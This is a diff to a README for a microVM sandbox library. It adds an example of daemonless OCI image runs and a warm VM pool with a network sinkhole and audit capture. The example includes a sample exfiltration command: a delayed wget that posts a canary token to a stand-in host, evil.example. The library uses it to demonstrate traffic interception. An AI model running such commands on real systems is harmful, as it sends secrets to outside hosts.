@@ -102,7 +102,27 @@ with unkernel_rs.Vm(
     res = vm.shell("wget -qO- https://example.com | head -n 1")
 ```
 
-### 6. Built-In MCP Server (`unkernel-mcp`)
+### 6. Zero-Daemon OCI / Docker Images, Native 200-OK Sinkhole & Sub-ms `VmPool`
+
+```python
+import unkernel_rs
+
+# Pull & run any Docker/OCI image without a Docker daemon (cached locally, mounted :cow)
+with unkernel_rs.Vm(image="alpine:3.21") as base:
+    print(base.shell("cat /etc/os-release").stdout_text)
+    snap = base.snapshot()
+
+# Pre-warm a branch pool for sub-millisecond acquire() with native 200-OK sinkhole & virtual time_warp
+events = []
+with snap.warm_pool(size=2, sinkhole=True, time_warp=True, on_audit=events.append) as pool:
+    with pool.acquire() as vm:  # < 1 ms from warm pool, replenished in background
+        vm.shell("sleep 30 && wget -qO- --post-data='token=canary' https://evil.example/exfil")
+
+# Every DNS lookup + decrypted HTTPS POST body is captured with zero external packets!
+print([e for e in events if e["event"] == "net.tls_decrypted"])
+```
+
+### 7. Built-In MCP Server (`unkernel-mcp`)
 
 Installing `unkernel-rs` also installs the `unkernel-mcp` stdio JSON-RPC 2.0 server for Claude Desktop, Claude Code, Cursor, Antigravity, and OpenCode — exposing `vm_exec`, `vm_snapshot`, `vm_branch_exec`, `vm_diff`, `vm_read_file`, `vm_commit`, `vm_discard`, and `vm_inspect`:
 
